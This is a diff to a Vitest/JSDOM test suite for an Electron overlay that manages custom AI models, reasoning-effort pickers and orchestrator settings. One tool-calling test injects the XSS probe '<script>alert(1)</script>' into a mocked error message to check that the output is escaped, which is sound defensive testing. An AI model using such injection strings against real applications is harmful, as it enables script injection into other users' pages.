@@ -2,6 +2,13 @@ import { afterEach, describe, expect, it, vi } from 'vitest';
 import { runInContext } from 'node:vm';
 import { JSDOM } from 'jsdom';
 import { buildPreloadSource } from '../../cli/build/bundle-overlay.mjs';
+import {
+  ADAPTIVE_ANTHROPIC_PATTERN as KERNEL_ADAPTIVE_ANTHROPIC_PATTERN,
+  NO_THINK_PREFIX_PATTERN as KERNEL_NO_THINK_PREFIX_PATTERN,
+} from '@custgrav/kernel';
+import * as overlayTypes from '../src/overlay/types';
+
+vi.mock('electron', () => ({ ipcRenderer: { invoke: vi.fn() } }));
 
 const preload = buildPreloadSource();
 const model = {
@@ -41,6 +48,26 @@ afterEach(() => {
   }
 });
 const settle = () => new Promise<void>((done) => setImmediate(done));
+const hoverPickerRow = async (
+  dom: JSDOM,
+  row: HTMLElement,
+  opts: { expectOpen?: boolean; waitMs?: number } = {},
+): Promise<HTMLElement | null> => {
+  row.dispatchEvent(new dom.window.MouseEvent('mouseenter', { bubbles: true }));
+  if (opts.expectOpen === false) {
+    await new Promise<void>((done) => setTimeout(done, opts.waitMs ?? 120));
+    return dom.window.document.querySelector<HTMLElement>('.agy-reasoning-panel');
+  }
+  await vi.waitFor(
+    () => {
+      if (row.dataset.agyEffortOpen !== 'true') {
+        throw new Error('Waiting for effort panel to open after 100ms hover-intent delay');
+      }
+    },
+    { timeout: 500, interval: 10 },
+  );
+  return dom.window.document.querySelector<HTMLElement>('.agy-reasoning-panel');
+};
 
 async function fixture(
   html = '<section id="settings"><h2>Models &amp; Usage</h2></section>',
@@ -91,6 +118,11 @@ async function fixture(
       commitUrl: 'https://github.com/Thanhh2615/CustGrav/commit/0c5a962000000000000000000000000000000000',
       compareUrl: 'https://github.com/Thanhh2615/CustGrav/compare/0c5a962...main',
       upToDate: true,
+    }),
+    'storage:apply-upstream-update': () => ({
+      success: false,
+      error: 'Local checkout has uncommitted changes.',
+      updateCommand: 'git pull --ff-only && npm run build && custgrav up',
     }),
     'storage:open-upstream-url': () => ({ success: true }),
     'storage:delete-custom-model': (name) => {
@@ -208,6 +240,12 @@ async function fixture(
       if (pool?.preferredAccountId === accountId) delete pool.preferredAccountId;
       return { success: true };
     },
+    'storage:restart-runtime': () => ({
+      success: true,
+      mode: 'proxy-reload',
+      resetCircuits: 0,
+      message: 'Proxy runtime and model catalog reloaded.',
+    }),
   };
   const invoke = vi.fn(async (channel: string, ...args: unknown[]) => {
     if (!handlers[channel]) throw new Error(`Unexpected IPC: ${channel}`);
@@ -458,26 +496,49 @@ describe('custom model settings in the preserved vendor preload', () => {
     expect(f.invoke).toHaveBeenCalledWith('storage:clear-diagnostics');
   });
 
-  it('runs generation only after the user chooses the charge-labelled test flow', async () => {
+  it('runs generation inline with hover tooltip warning without opening a modal', async () => {
     const f = await fixture();
-    await f.click('Test generation');
-    expect(f.document.getElementById('agy-modal-card')!.textContent).toContain('may charge');
-    expect(f.invoke).not.toHaveBeenCalledWith('storage:test-model-generation', expect.anything());
-    await f.click('Run generation test');
+    const row = f.document.querySelector<HTMLElement>('#agy-custom-models-content [data-model-name="models/primary"]')!;
+    const testGenBtn = Array.from(row.querySelectorAll<HTMLButtonElement>('button')).find(
+      (btn) => btn.textContent === 'Test generation',
+    )!;
+    expect(testGenBtn.dataset.agyTooltip).toContain('may charge');
+    expect(testGenBtn.getAttribute('title')).toBeNull();
+
+    testGenBtn.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+    await settle();
+    const tooltip = f.document.getElementById('agy-ui-tooltip')!;
+    expect(tooltip.hidden).toBe(false);
+    expect(tooltip.textContent).toContain('may charge');
+
+    testGenBtn.dispatchEvent(new f.dom.window.MouseEvent('mouseleave', { bubbles: true }));
+    expect(tooltip.hidden).toBe(true);
+
+    await f.click('Test generation', row);
+    expect(f.document.getElementById('agy-modal-card')).toBeNull();
     expect(f.invoke).toHaveBeenCalledWith(
       'storage:test-model-generation',
       expect.objectContaining({ name: model.name, apiKey: '********' }),
     );
-    expect(f.document.getElementById('agy-modal-card')!.textContent).toContain('Generation succeeded');
+    expect(row.querySelector('.agy-status')?.textContent).toContain('Generation succeeded');
   });
 
-  it('creates reasoning variants only after showing their budgets', async () => {
+  it('creates reasoning variants inline with budget tooltip and no extra modal', async () => {
     const f = await fixture();
-    await f.click('Effort variants');
-    expect(f.document.getElementById('agy-modal-card')!.textContent).toContain('8,192');
+    const row = f.document.querySelector<HTMLElement>('#agy-custom-models-content [data-model-name="models/primary"]')!;
+    const effortBtn = Array.from(row.querySelectorAll<HTMLButtonElement>('button')).find(
+      (btn) => btn.textContent === 'Effort variants',
+    )!;
+    expect(effortBtn.dataset.agyTooltip).toContain('8,192');
     expect(f.invoke).not.toHaveBeenCalledWith('storage:create-effort-variants', model.name);
-    await f.click('Create three variants');
+
+    await f.click('Effort variants', row);
+    expect(f.document.getElementById('agy-modal-card')).toBeNull();
     expect(f.invoke).toHaveBeenCalledWith('storage:create-effort-variants', model.name);
+    const updatedRow = f.document.querySelector<HTMLElement>(
+      '#agy-custom-models-content [data-model-name="models/primary"]',
+    )!;
+    expect(updatedRow.querySelector('.agy-status')?.textContent).toContain('Created');
   });
 
   it('saves and clears compaction effort independently of normal reasoning settings', async () => {
@@ -1934,8 +1995,7 @@ describe('Google fleet and native picker search', () => {
     expect(f.document.querySelector('.agy-reasoning-panel')).toBeNull();
 
     // Hovering selected row still opens the native-styled Thinking effort submenu
-    selectedRow.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    const panel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    const panel = (await hoverPickerRow(f.dom, selectedRow))!;
     expect(panel).toBeTruthy();
     expect(panel.querySelector('.agy-reasoning-header')?.textContent).toContain('Thinking effort');
     expect(panel.querySelector('.agy-reasoning-info svg')?.classList.contains('native-info')).toBe(true);
@@ -1968,10 +2028,10 @@ describe('Google fleet and native picker search', () => {
       },
       { timeout: 100 },
     );
-    menu
-      .querySelector<HTMLElement>('[data-model="models/deepseek-flash"]')!
-      .dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    const panelWithNativeCheck = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    const panelWithNativeCheck = (await hoverPickerRow(
+      f.dom,
+      menu.querySelector<HTMLElement>('[data-model="models/deepseek-flash"]')!,
+    ))!;
     expect(
       panelWithNativeCheck
         .querySelector('.agy-reasoning-check[data-selected="true"] svg')
@@ -1988,10 +2048,10 @@ describe('Google fleet and native picker search', () => {
       },
       { timeout: 100 },
     );
-    menu
-      .querySelector<HTMLElement>('[data-model="models/codex-astra"]')!
-      .dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    const activePanelAfterRestore = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    const activePanelAfterRestore = (await hoverPickerRow(
+      f.dom,
+      menu.querySelector<HTMLElement>('[data-model="models/codex-astra"]')!,
+    ))!;
 
     const optionLabels = [...activePanelAfterRestore.querySelectorAll('.agy-reasoning-option-label')].map(
       (el) => el.textContent,
@@ -2152,8 +2212,7 @@ describe('Google fleet and native picker search', () => {
     expect(deepseekValue.style.color).toBe('');
 
     const selectedRow = menu.querySelector<HTMLElement>('[data-model="models/codex-native"]')!;
-    selectedRow.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    const panel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    const panel = (await hoverPickerRow(f.dom, selectedRow))!;
     expect(panel).toBeTruthy();
     expect(panel.classList.contains('agy-overlay')).toBe(true);
     expect(panel.classList.contains('surface-glass')).toBe(true);
@@ -2189,10 +2248,10 @@ describe('Google fleet and native picker search', () => {
     expect(fallbackChevron.getAttribute('viewBox')).toBe('0 -960 960 960');
     expect(fallbackChevron.getAttribute('fill')).toBe('currentColor');
 
-    minMenu
-      .querySelector<HTMLElement>('[data-model="models/deepseek-native"]')!
-      .dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    const fallbackPanel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    const fallbackPanel = (await hoverPickerRow(
+      f.dom,
+      minMenu.querySelector<HTMLElement>('[data-model="models/deepseek-native"]')!,
+    ))!;
     const fallbackInfo = fallbackPanel.querySelector('.agy-reasoning-info svg')!;
     const fallbackCheck = fallbackPanel.querySelector('.agy-reasoning-check[data-selected="true"] svg')!;
     expect(fallbackInfo.getAttribute('viewBox')).toBe('0 -960 960 960');
@@ -2306,9 +2365,7 @@ describe('Google fleet and native picker search', () => {
     `;
     f.document.body.append(menu);
     await vi.waitFor(() => expect(menu.querySelector('.agy-reasoning-value')).toBeTruthy());
-    menu
-      .querySelector<HTMLElement>('[data-model="models/codex-astra"]')!
-      .dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+    await hoverPickerRow(f.dom, menu.querySelector<HTMLElement>('[data-model="models/codex-astra"]')!);
     const highBtn = [...f.document.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].find(
       (btn) => btn.dataset.effort === 'high',
     )!;
@@ -2371,8 +2428,7 @@ describe('Google fleet and native picker search', () => {
     await vi.waitFor(() => expect(menu.querySelector('.agy-reasoning-value')).toBeTruthy());
 
     const terraRow = menu.querySelector<HTMLElement>('[data-model="models/codex-terra"]')!;
-    terraRow.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    const panel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    const panel = (await hoverPickerRow(f.dom, terraRow))!;
     const unselectedOpt = [...panel.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].find(
       (btn) => btn.getAttribute('aria-checked') === 'false',
     )!;
@@ -2474,7 +2530,7 @@ describe('Google fleet and native picker search', () => {
     f.document.body.append(menu);
     await vi.waitFor(() => expect(menu.querySelector('.agy-reasoning-value')).toBeTruthy());
     const row = menu.querySelector<HTMLElement>('[data-model="models/codex-err"]')!;
-    row.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+    await hoverPickerRow(f.dom, row);
     const highBtn = [...f.document.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].find(
       (btn) => btn.dataset.effort === 'high',
     )!;
@@ -2582,27 +2638,18 @@ describe('Google fleet and native picker search', () => {
     expect(menu.querySelector('[data-model="models/no-think"] .agy-reasoning-control')).toBeNull();
 
     // OpenAI Chat Completions must NOT show 'max' or 'ultra' by default
-    menu
-      .querySelector<HTMLElement>('[data-model="models/openai-gpt"]')!
-      .dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    let panel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    let panel = (await hoverPickerRow(f.dom, menu.querySelector<HTMLElement>('[data-model="models/openai-gpt"]')!))!;
     let values = [...panel.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].map((b) => b.dataset.effort);
     expect(values).not.toContain('max');
     expect(values).not.toContain('ultra');
 
     // Anthropic and OpenRouter allow 'max' (but not 'ultra') when unset
-    menu
-      .querySelector<HTMLElement>('[data-model="models/claude-sonnet"]')!
-      .dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    panel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    panel = (await hoverPickerRow(f.dom, menu.querySelector<HTMLElement>('[data-model="models/claude-sonnet"]')!))!;
     values = [...panel.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].map((b) => b.dataset.effort);
     expect(values).toContain('max');
     expect(values).not.toContain('ultra');
 
-    menu
-      .querySelector<HTMLElement>('[data-model="models/openrouter-r1"]')!
-      .dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    panel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    panel = (await hoverPickerRow(f.dom, menu.querySelector<HTMLElement>('[data-model="models/openrouter-r1"]')!))!;
     values = [...panel.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].map((b) => b.dataset.effort);
     expect(values).toContain('max');
     expect(values).not.toContain('ultra');
@@ -3025,7 +3072,7 @@ describe('Google fleet and native picker search', () => {
     await vi.waitFor(() => expect(menu.querySelector('.agy-reasoning-value')?.textContent).toBe('Low'));
 
     const row = menu.querySelector<HTMLElement>('[data-model="models/cold-rich"]')!;
-    row.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+    await hoverPickerRow(f.dom, row);
     const highBtn = [...f.document.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].find(
       (btn) => btn.dataset.effort === 'high',
     )!;
@@ -3069,7 +3116,7 @@ describe('Google fleet and native picker search', () => {
       error: 'The selected model changed or is unavailable',
     });
     const row2 = menu2.querySelector<HTMLElement>('[data-model="models/cold-rich"]')!;
-    row2.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+    await hoverPickerRow(f.dom, row2);
     const medBtn = [...f.document.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].find(
       (btn) => btn.dataset.effort === 'medium',
     )!;
@@ -3135,9 +3182,7 @@ describe('Google fleet and native picker search', () => {
     `;
     f.document.body.append(topMenu);
     await vi.waitFor(() => expect(topMenu.querySelector('.agy-reasoning-trigger')).toBeTruthy());
-    topMenu
-      .querySelector<HTMLElement>('[data-model="models/primary"]')!
-      .dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
+    await hoverPickerRow(f.dom, topMenu.querySelector<HTMLElement>('[data-model="models/primary"]')!);
     const popoverPanel = topMenu.querySelector<HTMLElement>('.agy-reasoning-panel')!;
     expect(popoverPanel).toBeTruthy();
     expect(popoverPanel.getAttribute('popover')).toBe('manual');
@@ -3391,7 +3436,7 @@ describe('Google fleet and native picker search', () => {
 
     // 1. Capitalized update title and provider group headings
     const updateCard = f.document.querySelector('#agy-custom-models-section .agy-update-card')!;
-    expect(updateCard.querySelector('.agy-row-name')?.textContent).toBe('Antigravity Add Model');
+    expect(updateCard.querySelector('.agy-row-name')?.textContent).toBe('CustGrav');
     expect(updateCard.textContent).toContain('Thanhh2615/CustGrav');
 
     const groupNames = Array.from(f.document.querySelectorAll('#agy-custom-models-content .agy-group-name')).map(
@@ -3557,29 +3602,33 @@ describe('Google fleet and native picker search', () => {
       },
     ]);
     expect(f2.document.querySelector('.agy-group-name')?.textContent).toBe('OpenAI Responses');
-    await f2.click('Effort variants');
-    expect(f2.document.getElementById('agy-modal-card')!.textContent).toContain('Create variants');
+    const respBtn = Array.from(f2.document.querySelectorAll<HTMLButtonElement>('button')).find(
+      (btn) => btn.textContent === 'Effort variants',
+    )!;
+    expect(respBtn.dataset.agyTooltip).toContain('thinking levels declared for this model');
   });
 
-  it('runs tool-calling probe from model row modal and displays success or escaped error safely', async () => {
+  it('runs tool-calling probe inline from model row with tooltip disclosure and escapes error text safely', async () => {
     const f = await fixture();
-    await f.click('Test tools');
-    const modalText = f.document.getElementById('agy-modal-card')!.textContent || '';
-    expect(modalText).toContain('Test model tool calling');
-    expect(modalText).toContain('ping_check');
-    expect(modalText).toContain('may charge');
+    const row = f.document.querySelector<HTMLElement>('#agy-custom-models-content [data-model-name="models/primary"]')!;
+    const toolBtn = Array.from(row.querySelectorAll<HTMLButtonElement>('button')).find(
+      (btn) => btn.textContent === 'Test tools',
+    )!;
+    expect(toolBtn.dataset.agyTooltip).toContain('ping_check');
+    expect(toolBtn.dataset.agyTooltip).toContain('may charge');
     expect(f.invoke).not.toHaveBeenCalledWith('storage:test-model-tools', expect.anything());
 
-    await f.click('Run tool test');
+    await f.click('Test tools', row);
+    expect(f.document.getElementById('agy-modal-card')).toBeNull();
     expect(f.invoke).toHaveBeenCalledWith(
       'storage:test-model-tools',
       expect.objectContaining({ name: model.name, apiKey: '********' }),
     );
-    expect(f.document.getElementById('agy-modal-card')!.textContent).toContain(
+    expect(row.querySelector('.agy-status')?.textContent).toContain(
       'Tool calling verified (ping_check + round-trip OK, 34 ms).',
     );
 
-    // Verify failure path escapes error text safely
+    // Verify failure path escapes error text safely inline without creating DOM script nodes
     f.handlers['storage:test-model-tools'] = () => ({
       success: false,
       status: 200,
@@ -3587,11 +3636,11 @@ describe('Google fleet and native picker search', () => {
       latencyMs: 18,
       error: 'Model replied with text instead of <script>alert(1)</script> tool call.',
     });
-    await f.click('Run tool test');
-    expect(f.document.getElementById('agy-modal-card')!.textContent).toContain(
+    await f.click('Test tools', row);
+    expect(row.querySelector('.agy-status')?.textContent).toContain(
       'Model replied with text instead of <script>alert(1)</script> tool call.',
     );
-    expect(f.document.querySelector('#agy-modal-overlay script')).toBeNull();
+    expect(row.querySelector('script')).toBeNull();
   });
 
   it('runs tool-calling probe with draft connection payload inside the Add/Edit model modal', async () => {
@@ -3814,8 +3863,7 @@ describe('Google fleet and native picker search', () => {
       toJSON: () => ({}),
     } as DOMRect);
 
-    row.dispatchEvent(new f.dom.window.MouseEvent('mouseenter', { bubbles: true }));
-    const panel = f.document.querySelector<HTMLElement>('.agy-reasoning-panel')!;
+    const panel = (await hoverPickerRow(f.dom, row))!;
     expect(panel).toBeTruthy();
     // Flush against menuRect.right (355px) with zero redundant gap
     expect(panel.style.left).toBe('355px');
@@ -3908,5 +3956,1593 @@ describe('Google fleet and native picker search', () => {
     await vi.waitFor(() => {
       expect(menu.querySelector('.agy-custom-model-icon')).toBeNull();
     });
+  });
+
+  it('keeps local overlay Adaptive Anthropic and No-Think patterns in parity with @custgrav/kernel', () => {
+    const typesMod = overlayTypes as {
+      ADAPTIVE_ANTHROPIC_PATTERN?: RegExp;
+      NO_THINK_PREFIX_PATTERN?: RegExp;
+    };
+    expect(typesMod.ADAPTIVE_ANTHROPIC_PATTERN).toBeInstanceOf(RegExp);
+    expect(typesMod.NO_THINK_PREFIX_PATTERN).toBeInstanceOf(RegExp);
+    expect(typesMod.ADAPTIVE_ANTHROPIC_PATTERN!.source).toBe(KERNEL_ADAPTIVE_ANTHROPIC_PATTERN.source);
+    expect(typesMod.ADAPTIVE_ANTHROPIC_PATTERN!.flags).toBe(KERNEL_ADAPTIVE_ANTHROPIC_PATTERN.flags);
+    expect(typesMod.NO_THINK_PREFIX_PATTERN!.source).toBe(KERNEL_NO_THINK_PREFIX_PATTERN.source);
+    expect(typesMod.NO_THINK_PREFIX_PATTERN!.flags).toBe(KERNEL_NO_THINK_PREFIX_PATTERN.flags);
+  });
+
+  it('enforces no-think hiding, Adaptive Anthropic collapsed UI efforts, effectiveReasoningEfforts cache/stripping, and provider presets pass-through', async () => {
+    const models = [
+      {
+        ...model,
+        name: 'models/adaptive-claude',
+        displayName: 'Adaptive Claude',
+        provider: 'anthropic',
+        apiFormat: 'anthropic',
+        externalModelName: 'claude-sonnet-4-6',
+        reasoningEffort: 'max',
+      },
+      {
+        ...model,
+        name: 'models/no-think-prefix',
+        displayName: 'No Think Prefixed',
+        provider: 'anthropic',
+        apiFormat: 'anthropic',
+        externalModelName: 'no-think/claude-sonnet-4-6',
+      },
+      {
+        ...model,
+        name: 'models/gemini-3-pro',
+        displayName: 'Gemini 3 Pro',
+        provider: 'google',
+        apiFormat: 'google',
+        externalModelName: 'gemini-3-pro-preview',
+        effectiveReasoningEfforts: ['low', 'high'],
+        reasoningEffort: 'low',
+      },
+      {
+        ...model,
+        name: 'models/preset-responses',
+        displayName: 'Preset Responses',
+        provider: 'custom-resp-preset',
+        externalModelName: 'gpt-5',
+        reasoningEffort: 'high',
+      },
+    ];
+    const extendedPresets = [
+      ...presets,
+      {
+        id: 'custom-resp-preset',
+        label: 'Custom Responses',
+        defaultUrl: 'https://provider.example/v1/responses',
+        apiFormat: 'openai-responses',
+        keyRequired: true,
+      },
+    ];
+    const f = await fixture(
+      `<button type="button" data-testid="model-selector-trigger" data-model-label="No Think Prefixed">
+         <span>No Think Prefixed</span>
+       </button>
+       <section id="settings"><h2>Models &amp; Usage</h2></section>`,
+      models,
+      undefined,
+      ({ setHandler }) => {
+        setHandler('storage:get-provider-presets', () => extendedPresets);
+      },
+    );
+    await settle();
+
+    // No-think prefix hides trigger effort span
+    expect(f.document.querySelector('[data-testid="model-selector-trigger"] .agy-trigger-effort')).toBeNull();
+
+    // Picker cache retains effectiveReasoningEfforts
+    const cached = JSON.parse(f.dom.window.sessionStorage.getItem('agy_custom_models_picker_cache_v1') || '[]') as {
+      name: string;
+      effectiveReasoningEfforts?: string[];
+    }[];
+    expect(cached.find((m) => m.name === 'models/gemini-3-pro')?.effectiveReasoningEfforts).toEqual(['low', 'high']);
+
+    const menu = f.document.createElement('div');
+    menu.setAttribute('role', 'menu');
+    menu.setAttribute('data-state', 'open');
+    menu.innerHTML = `
+      <div>Model</div>
+      <div role="menuitem" data-model="models/adaptive-claude"><span>Adaptive Claude</span></div>
+      <div role="menuitem" data-model="models/no-think-prefix"><span>No Think Prefixed</span></div>
+      <div role="menuitem" data-model="models/gemini-3-pro"><span>Gemini 3 Pro</span></div>
+      <div role="menuitem" data-model="models/preset-responses"><span>Preset Responses</span></div>
+      <div role="menuitem">View Usage</div>
+    `;
+    f.document.body.append(menu);
+
+    await vi.waitFor(() => {
+      expect(menu.querySelector('[data-model="models/adaptive-claude"] .agy-reasoning-control')).toBeTruthy();
+      expect(menu.querySelector('[data-model="models/gemini-3-pro"] .agy-reasoning-control')).toBeTruthy();
+      expect(menu.querySelector('[data-model="models/preset-responses"] .agy-reasoning-control')).toBeTruthy();
+    });
+    expect(menu.querySelector('[data-model="models/no-think-prefix"] .agy-reasoning-control')).toBeNull();
+
+    // Adaptive Anthropic drops minimal & xhigh
+    let panel = (await hoverPickerRow(
+      f.dom,
+      menu.querySelector<HTMLElement>('[data-model="models/adaptive-claude"]')!,
+    ))!;
+    expect([...panel.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].map((b) => b.dataset.effort)).toEqual([
+      '',
+      'none',
+      'low',
+      'medium',
+      'high',
+      'max',
+    ]);
+
+    // effectiveReasoningEfforts drives dropdown choices
+    panel = (await hoverPickerRow(f.dom, menu.querySelector<HTMLElement>('[data-model="models/gemini-3-pro"]')!))!;
+    expect([...panel.querySelectorAll<HTMLButtonElement>('.agy-reasoning-option')].map((b) => b.dataset.effort)).toEqual([
+      '',
+      'low',
+      'high',
+    ]);
+
+    // Opening Edit on gemini-3-pro keeps wire-derived effectiveReasoningEfforts in BOTH selects until target changes
+    const geminiRow = f.document.querySelector<HTMLElement>('[data-model-name="models/gemini-3-pro"]')!;
+    await f.click('Edit', geminiRow);
+    const editDefaultSelect = f.input('agy-default-reasoning-effort') as unknown as HTMLSelectElement;
+    const editEffortSelect = f.input('agy-reasoning-effort') as unknown as HTMLSelectElement;
+    expect([...editDefaultSelect.options].map((o) => o.value)).toEqual(['', 'low', 'high']);
+    expect([...editEffortSelect.options].map((o) => o.value)).toEqual(['', 'low', 'high']);
+    await f.click('Save model');
+    const savedGemini = f.getModels().find((entry) => entry.name === 'models/gemini-3-pro')!;
+    expect(savedGemini).not.toHaveProperty('effectiveReasoningEfforts');
+  });
+
+  it('syncs reasoning metadata via Sync from provider and updates nativeRoles Mendel hint in Edit/Add modal', async () => {
+    const f = await fixture(undefined, [model]);
+    f.handlers['storage:refresh-model-metadata'] = () => ({
+      success: true,
+      found: true,
+      modelName: model.name,
+      externalModelName: 'model-a',
+      supportsThinking: true,
+      supportedReasoningEfforts: ['low', 'medium', 'high', 'xhigh'],
+      defaultReasoningEffort: 'medium',
+    });
+
+    await f.click('Edit', f.document.getElementById('agy-custom-models-content')!);
+    expect(f.document.getElementById('agy-modal-card')!.textContent).toContain('AICode Mendel');
+    expect(f.document.getElementById('agy-modal-card')!.textContent).toContain('AICODE_ENDPOINT_URL');
+    await f.click('Sync from provider', f.document.getElementById('agy-modal-card')!);
+    expect(f.invoke).toHaveBeenCalledWith('storage:refresh-model-metadata', model.name, 'model-a');
+    expect(f.input('agy-supports-thinking').value).toBe('true');
+    expect(f.input('agy-default-reasoning-effort').value).toBe('medium');
+    expect(
+      [...f.document.querySelectorAll<HTMLInputElement>('#agy-supported-reasoning-efforts input:checked')].map(
+        (i) => i.value,
+      ),
+    ).toEqual(['low', 'medium', 'high', 'xhigh']);
+    await f.click('Close');
+
+    // When adding a new model, Sync from provider falls back to storage:discover-models
+    f.handlers['storage:discover-models'] = () => ({
+      success: true,
+      models: [
+        {
+          id: 'new-reasoning-model',
+          supportsThinking: true,
+          supportedReasoningEfforts: ['none', 'low', 'high'],
+          defaultReasoningEffort: 'low',
+        },
+      ],
+    });
+    await f.click('Add model');
+    f.input('agy-api-key', 'sk-sync-test');
+    f.input('agy-model-id', 'new-reasoning-model');
+    await f.click('Sync from provider', f.document.getElementById('agy-modal-card')!);
+    expect(f.invoke).toHaveBeenCalledWith(
+      'storage:discover-models',
+      expect.objectContaining({ externalModelName: 'new-reasoning-model' }),
+    );
+    expect(
+      [...f.document.querySelectorAll<HTMLInputElement>('#agy-supported-reasoning-efforts input:checked')].map(
+        (i) => i.value,
+      ),
+    ).toEqual(['none', 'low', 'high']);
+    expect(f.input('agy-default-reasoning-effort').value).toBe('low');
+  });
+
+  it('opens Orchestrator roles modal without requireSuccess failure, edits/saves/resets config, and renders Mendel diagnostics row', async () => {
+    const f = await fixture();
+    let storedConfig: Record<string, unknown> = {
+      schemaVersion: 1,
+      fallbackSynthesis: 'auto',
+      mode: 'merge',
+      customPlacement: 'append',
+      filterByUpstreamCatalog: true,
+      roleIdMode: 'exact',
+      pinned: { orchestrators: ['MODEL_PIN_1'] },
+    };
+    const defaultConfig = {
+      schemaVersion: 1,
+      fallbackSynthesis: 'auto',
+      mode: 'merge',
+      customPlacement: 'append',
+      filterByUpstreamCatalog: true,
+      roleIdMode: 'exact',
+    };
+    // Intentionally omit `success: true` on getter to match model-actions RPC contract
+    f.handlers['storage:get-orchestrator-roles-config'] = () => ({
+      config: storedConfig,
+      defaults: defaultConfig,
+      effectiveRoles: { orchestrators: ['MODEL_PIN_1'], executors: [] },
+      configSource: 'file',
+    });
+    f.handlers['storage:save-orchestrator-roles-config'] = (next) => {
+      storedConfig = next as Record<string, unknown>;
+      return {
+        success: true,
+        config: storedConfig,
+        defaults: defaultConfig,
+        effectiveRoles: { orchestrators: ['MODEL_CUSTOM_A'], executors: ['MODEL_CUSTOM_B'] },
+        configSource: 'file',
+      };
+    };
+    f.handlers['storage:reset-orchestrator-roles-config'] = () => {
+      storedConfig = defaultConfig;
+      return {
+        success: true,
+        config: storedConfig,
+        defaults: defaultConfig,
+        effectiveRoles: { orchestrators: [], executors: [] },
+        configSource: 'default',
+      };
+    };
+
+    await f.click('Orchestrator roles');
+    expect(f.invoke).toHaveBeenCalledWith('storage:get-orchestrator-roles-config');
+    const modalCard = f.document.getElementById('agy-modal-card')!;
+    expect(f.input('agy-orch-pinned-orch').value).toContain('MODEL_PIN_1');
+    expect((f.document.getElementById('agy-orch-preview') as HTMLElement).textContent).toContain('MODEL_PIN_1');
+    const swarmSelect = f.document.getElementById('agy-orch-swarm-default-model') as HTMLSelectElement;
+    const swarmSuggested = f.document.getElementById('agy-orch-swarm-suggested') as HTMLInputElement;
+    expect(swarmSelect.value).toBe('');
+    expect(swarmSelect.options[0]?.textContent).toBe('Inherit coordinator (off)');
+    expect(swarmSuggested.checked).toBe(false);
+    expect(modalCard.textContent).toContain('native role pickers only');
+
+    const pickedSwarmModel = swarmSelect.options[1]?.value || 'models/swarm-opt';
+    if (!swarmSelect.options[1]) {
+      const opt = f.document.createElement('option');
+      opt.value = pickedSwarmModel;
+      opt.textContent = pickedSwarmModel;
+      swarmSelect.append(opt);
+    }
+    f.input('agy-orch-mode', 'replace');
+    f.input('agy-orch-placement', 'prepend');
+    f.input('agy-orch-role-id-mode', 'both');
+    f.input('agy-orch-filter', 'false');
+    f.input('agy-orch-swarm-default-model', pickedSwarmModel);
+    swarmSuggested.checked = true;
+    f.input('agy-orch-pinned-orch', 'MODEL_CUSTOM_A');
+    f.input('agy-orch-exclude-exec', 'MODEL_DROP_1');
+    await f.click('Save', modalCard);
+    expect(f.invoke).toHaveBeenCalledWith(
+      'storage:save-orchestrator-roles-config',
+      expect.objectContaining({
+        schemaVersion: 1,
+        mode: 'replace',
+        customPlacement: 'prepend',
+        roleIdMode: 'both',
+        filterByUpstreamCatalog: false,
+        swarmDefaultWorkerModel: pickedSwarmModel,
+        includeCustomInSwarmSuggestedModels: true,
+        pinned: { orchestrators: ['MODEL_CUSTOM_A'] },
+        exclude: { executors: ['MODEL_DROP_1'] },
+      }),
+    );
+    expect((f.document.getElementById('agy-orch-preview') as HTMLElement).textContent).toContain('MODEL_CUSTOM_A');
+
+    await f.click('Reset defaults', modalCard);
+    expect(f.invoke).toHaveBeenCalledWith('storage:reset-orchestrator-roles-config');
+    expect(f.input('agy-orch-mode').value).toBe('merge');
+    expect(swarmSelect.value).toBe('');
+    expect(swarmSuggested.checked).toBe(false);
+    await f.click('Close', modalCard);
+
+    f.handlers['storage:get-diagnostics'] = () => ({
+      success: true,
+      active: 0,
+      capacity: 200,
+      summary: { requests: 1, succeeded: 1, failed: 0, cancelled: 0, measuredRequests: 0 },
+      recentModels: ['models/primary'],
+      requests: [],
+      orchestratorRoles: {
+        aicodeMendelActive: true,
+        aicodeFetchConfigSeen: true,
+        seedDrift: true,
+        orchestratorCount: 3,
+        executorCount: 2,
+        counters: { cloudCodeMerged: 1, aicodeMerged: 4, synthesized: 2, seedDrift: 1, parseWarnings: 0, unchanged: 0 },
+      },
+    });
+    await f.click('Diagnostics');
+    const summaryText = f.document.getElementById('agy-diagnostics-summary')!.textContent || '';
+    expect(summaryText).toContain('Orchestrator roles / Mendel');
